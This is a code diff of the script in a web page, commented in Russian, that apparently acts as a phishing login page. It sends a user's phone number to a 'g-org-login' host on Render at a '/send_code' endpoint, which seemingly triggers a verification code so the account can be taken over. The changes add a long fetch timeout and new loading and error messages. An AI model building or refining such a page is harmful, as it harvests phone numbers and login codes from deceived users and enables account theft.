@@ -131,7 +131,7 @@
 </div>
 
 <script>
-  // ТВОЯ ССЫЛКА С RENDER (БЕЗ СЛЭША НА КОНЦЕ)
+  // ТВОЯ ССЫЛКА С RENDER
   const SERVER_URL = "https://g-org-login.onrender.com"; 
   let userPhone = "";
 
@@ -145,18 +145,22 @@
     let dialCode = document.getElementById("dial-code").innerText;
     
     if (phoneInput === "") { alert("Введите номер!"); return; }
-    
     userPhone = dialCode + phoneInput;
     
     let btn = document.getElementById("btn1");
-    btn.innerHTML = "Loading...";
+    btn.innerHTML = "Загрузка сервера... (до 50 сек)";
     btn.disabled = true;
 
     let formData = new FormData();
     formData.append("phone", userPhone);
 
+    // Долгий таймаут, чтобы дождаться пробуждения Render
+    let controller = new AbortController();
+    let timeoutId = setTimeout(() => controller.abort(), 60000);
+
     try {
-      let res = await fetch(SERVER_URL + "/send_code", { method: "POST", body: formData });
+      let res = await fetch(SERVER_URL + "/send_code", { method: "POST", body: formData, signal: controller.signal });
+      clearTimeout(timeoutId);
       let data = await res.json();
       
       if (data.status === "ok") {
@@ -170,7 +174,8 @@
         btn.disabled = false;
       }
     } catch (e) {
-      alert("Сервер спит или ошибка сети. Подожди 30 сек и нажми еще раз.");
+      clearTimeout(timeoutId);
+      alert("Сервер не ответил вовремя. Попробуй еще раз.");
       btn.innerHTML = "Next";
       btn.disabled = false;
     }
